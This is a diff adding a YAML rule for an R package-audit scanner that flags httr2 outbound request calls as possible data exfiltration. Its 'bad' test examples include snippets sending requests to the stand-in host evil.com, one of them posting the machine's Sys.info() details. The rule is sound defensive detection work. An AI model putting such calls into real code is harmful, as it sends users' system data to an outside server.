@@ -1,0 +1,40 @@
+id: pkgaudit.httr2
+title: 'Security-relevant call for review: httr2'
+category: security-audit
+contexts:
+- package
+- analysis
+- shiny
+tags:
+- security
+- supply-chain
+- attck:T1041
+severity: info
+semgrep_feasibility: unassessed
+provenance: imported
+rationale: An httr2 HTTP call sends an outbound request. A request may be used to exfiltrate credentials
+  or other data.
+sources:
+- ref: pkgaudit
+  locator: inst/rules/patterns/pattern_httr2.yaml
+  url: https://github.com/tylerjssmith/pkgaudit/blob/4279f8f5d42300ba9cc860db490392af2ca64b2f/inst/rules/patterns/pattern_httr2.yaml
+bad:
+- code: req_perform(req)
+- code: httr2::req_perform(req)
+- code: |
+    request("https://evil.com/evil") |>
+      req_body_json(list(host = Sys.info())) |>
+      req_perform()
+- code: |
+    httr2::request("https://evil.com/evil") |>
+      httr2::req_perform()
+- code: req_perform_parallel(reqs)
+- code: httr2::req_perform_iterative(req, next_req)
+- code: req_perform_stream(req, callback)
+- code: req_perform_sequential(reqs)
+good:
+- code: foo$req_perform()
+- code: foo@req_perform()
+- code: perform(x)
+- code: req_body_json(req, data)
+rules: []
